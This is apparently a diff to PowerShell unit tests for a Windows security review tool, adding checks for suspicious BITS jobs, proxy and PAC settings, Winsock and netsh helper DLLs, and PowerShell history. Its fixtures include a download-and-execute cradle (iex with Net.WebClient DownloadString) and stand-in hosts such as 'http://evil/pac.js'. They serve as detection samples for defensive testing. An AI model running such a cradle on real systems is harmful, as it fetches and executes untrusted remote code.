@@ -146,6 +146,14 @@ foreach ($preview in @($false,$true)) {
  if ($rows[0].Finding -notmatch '^LOW') { throw 'Allowlisted extension severity' }
  Assert-Count 1 @(Get-ServiceCommandReview -Services @([pscustomobject]@{ Type=16; PSChildName='MicrosoftExample'; ImagePath='C:\Tools\service.exe'; Status='NotSigned' })) 'Service imitation'
  Assert-Count 0 @(Get-ServiceCommandReview -Services @([pscustomobject]@{ Type=16; PSChildName='AdobeExample'; ImagePath='C:\Tools\service.exe'; Status='Valid'; Signer='O=Adobe Inc.' })) 'Vendor service'
+ Assert-Count 1 @(Get-BitsJobReview -Jobs @([pscustomobject]@{ DisplayName='Updater'; OwnerAccount='PC\bob'; JobState='Transferred'; FileList=@([pscustomobject]@{ RemoteName='http://x/a.exe'; LocalName='C:\Users\bob\a.exe' }) })) 'BITS job'
+ Assert-Count 0 @(Get-BitsJobReview -Jobs @()) 'No BITS jobs'
+ Assert-Count 2 @(Get-ProxySettingReview -Settings @([pscustomobject]@{ Hive='HKCU'; ProxyEnable=1; ProxyServer='10.0.0.9:8080'; AutoConfigURL='http://evil/pac.js' })) 'Proxy + PAC'
+ Assert-Count 0 @(Get-ProxySettingReview -Settings @([pscustomobject]@{ Hive='HKCU'; ProxyEnable=0; ProxyServer='10.0.0.9:8080'; AutoConfigURL=$null })) 'Disabled proxy'
+ Assert-Count 1 @(Get-NetworkProviderDllReview -SystemRoot 'C:\Windows' -CatalogLines @('Provider Path: C:\Windows\system32\mswsock.dll','Provider Path: C:\Tools\lsp.dll') -NetshHelpers @([pscustomobject]@{ Name='ifmon'; Dll='ifmon.dll' })) 'Winsock outside System32'
+ Assert-Count 1 @(Get-NetworkProviderDllReview -SystemRoot 'C:\Windows' -CatalogLines @() -NetshHelpers @([pscustomobject]@{ Name='bad'; Dll='C:\Users\Public\h.dll' })) 'Netsh helper outside System32'
+ Assert-Count 1 @(Get-PowerShellHistoryReview -Histories @([pscustomobject]@{ User='bob'; Path='h.txt'; Lines=@('Get-Date','iex (New-Object Net.WebClient).DownloadString("http://x")') })) 'Suspicious history'
+ Assert-Count 0 @(Get-PowerShellHistoryReview -Histories @([pscustomobject]@{ User='bob'; Path='h.txt'; Lines=@('Get-Date','ls') })) 'Clean history'
 }
 $WhatIfPreference=$false
 Write-Host 'New review checks passed with and without WhatIf.'
